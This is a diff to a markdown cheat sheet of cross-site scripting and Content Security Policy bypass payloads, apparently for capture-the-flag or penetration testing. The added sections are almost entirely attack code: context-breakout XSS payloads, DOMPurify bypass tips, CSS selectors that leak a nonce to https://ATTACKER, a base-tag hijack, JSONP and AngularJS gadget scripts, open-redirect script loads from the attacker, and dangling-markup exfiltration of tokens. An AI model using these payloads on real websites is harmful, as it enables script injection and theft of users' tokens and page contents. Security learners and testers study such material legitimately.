@@ -31,6 +31,37 @@
 <iframe src="data:text/html,<script>alert(5)</script>"></iframe>
 ```
 
+## Context Breakouts
+
+Pick the payload based on where the input lands:
+
+```html
+<!-- HTML body -->
+<img src=x onerror=alert(1)>
+
+<!-- Double-quoted attribute -->
+" autofocus onfocus=alert(1) x="
+
+<!-- Single-quoted attribute -->
+' autofocus onfocus=alert(1) x='
+
+<!-- URL / href -->
+javascript:alert(1)
+
+<!-- Inside a JavaScript string -->
+';alert(1);//
+\';alert(1);//
+
+<!-- Inside a template literal -->
+${alert(1)}
+
+<!-- Closing an existing tag -->
+</script><svg onload=alert(1)>
+--><svg onload=alert(1)>
+```
+
+Test in the same browser family as the bot; parser differences matter for attribute breakouts and mutation XSS.
+
 ## Bot Exfil
 
 ```html
@@ -66,6 +97,8 @@ Link: <https://ATTACKER/leak.png>; rel=preload; as=image; referrerpolicy=unsafe-
 ```html
 <math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror=alert(1)>">
 ```
+
+DOMPurify bypasses are version- and browser-specific. Identify the loaded version from `package.json`, source maps, or license comments, then test nested namespaces, forms, `<math>/<svg>` mutation, and `javascript:` URI handling in the same browser as the bot. Always inspect the sanitized HTML in the DOM inspector rather than trusting the raw response.
 
 ## Parentheses Filtered
 
@@ -212,16 +245,16 @@ Triage questions:
 
 ## XS Leak (CSS Injection)
 
-usually to leak nonce
-
-[https://waituck.sg/2023/12/11/0ctf-2023-newdiary-writeup.html](https://waituck.sg/2023/12/11/0ctf-2023-newdiary-writeup.html)
+Usually used to leak a nonce or CSRF token one character at a time:
 
 ```css
-input[name="nonce"][value^="a"] { background:
-url("HOOK?data=a");display: block !important; }
-
-
+input[name="nonce"][value^="a"] { background: url("https://ATTACKER/?data=a"); display: block !important; }
+input[name="nonce"][value^="b"] { background: url("https://ATTACKER/?data=b"); display: block !important; }
 ```
+
+[0CTF 2023 newdiary writeup](https://waituck.sg/2023/12/11/0ctf-2023-newdiary-writeup.html)
+
+Test style injection with attribute selectors on tokens in meta tags, hidden inputs, and link hrefs. CSS exfil requires the attacker origin to be allowed by `style-src`/`img-src` or a stylesheet import.
 
 ## CSS And Events
 
@@ -233,16 +266,100 @@ aaaa
 <p style="animation: x;" onanimationstart="alert()">XSS</p>
 <p style="animation: x;" onanimationend="alert()">XSS</p>
 
-# Payload that injects an invisible overlay that triggers if anywhere on the page is clicked:
+<!-- Invisible overlay that triggers if anywhere on the page is clicked -->
 <div style="position:fixed;top:0;right:0;bottom:0;left:0;background: rgba(0, 0, 0, 0.5);z-index: 5000;" onclick="alert(1)"></div>
-# Moving your mouse anywhere over the page:
-<div style="position:fixed;top:0;right:0;bottom:0;left:0;background: rgba(0, 0, 0, 0.0);z-index: 5000;" onmouseover="alert(1)"></div>
 
+<!-- Moving the mouse anywhere over the page triggers the event -->
+<div style="position:fixed;top:0;right:0;bottom:0;left:0;background: rgba(0, 0, 0, 0.0);z-index: 5000;" onmouseover="alert(1)"></div>
 ```
 
 ## CSP Bypass
 
-* [HackTricks CSP bypass](https://hacktricks.boitatech.com.br/pentesting-web/content-security-policy-csp-bypass)
+Read the policy first:
+
+```bash
+curl -sI http://HOST/ | grep -i content-security-policy
+```
+
+Look for:
+
+```text
+script-src 'unsafe-inline'      inline scripts allowed
+script-src 'unsafe-eval'        eval/Function allowed
+script-src *                    any script origin (not inline)
+script-src data: blob:          data/blob scripts allowed
+script-src 'self'               same-origin script files
+script-src cdn.example          whitelisted CDN or JSONP domain
+strict-dynamic                  host allowlist ignored when nonce/hash present
+missing base-uri                <base> tag hijack
+missing frame-ancestors         clickjacking
+missing object-src              legacy plugin/object loading
+```
+
+### Base Tag Hijack
+
+If HTML injection happens before a relative script tag and `base-uri` is missing:
+
+```html
+<base href="https://ATTACKER/">
+```
+
+Then the page's own relative scripts load from the attacker:
+
+```html
+<script src="/app.js"></script>
+```
+
+The injected `<base>` must come before the relative script tag in the document.
+
+### Nonce Reuse
+
+If a valid nonce is reflected, leaked through CSS/DOM, or reused across responses:
+
+```html
+<script nonce="KNOWN_NONCE">alert(1)</script>
+```
+
+When `'strict-dynamic'` is present, an allowed script can also create new script elements that inherit trust; look for script gadgets or DOM XSS sinks in already-allowed scripts.
+
+### Whitelisted CDNs And JSONP
+
+```html
+<script src="https://allowed.example/jsonp?callback=alert(1)"></script>
+<script src="https://allowed.example/angular.min.js"></script>
+<div ng-app>{{constructor.constructor('alert(1)')()}}</div>
+<script src="data:text/javascript,alert(1)"></script>
+```
+
+Notes:
+
+- JSONP endpoints on an allowed origin execute the callback.
+- Old AngularJS libraries on a whitelisted CDN can be abused with expressions when auto-bootstrap is possible.
+- Hosted JS upload endpoints, source-map domains, and user-content CDNs may allow attacker-controlled scripts.
+- `data:`/`blob:` script sources only work when the policy allows them.
+
+### Open Redirects On Allowed Origins
+
+If an allowed script origin has an open redirect or user-upload route:
+
+```html
+<script src="https://allowed.example/redirect?next=https://ATTACKER/x.js"></script>
+<script src="https://allowed.example/uploads/ATTACKER.js"></script>
+```
+
+### Dangling Markup Exfil
+
+When scripts are blocked but `img-src`/`form-action`/`connect-src` is loose, steal page contents through resource requests:
+
+```html
+<img src="https://ATTACKER/?leak=
+<form action="https://ATTACKER/"><input name="token" value="
+```
+
+## CSP And Header References
+
+- [HackTricks: CSP Bypass](https://book.hacktricks.wiki/en/pentesting-web/content-security-policy-csp-bypass.html)
+- [Content Security Policy Reference](https://content-security-policy.com/)
 
 ## Resources
 
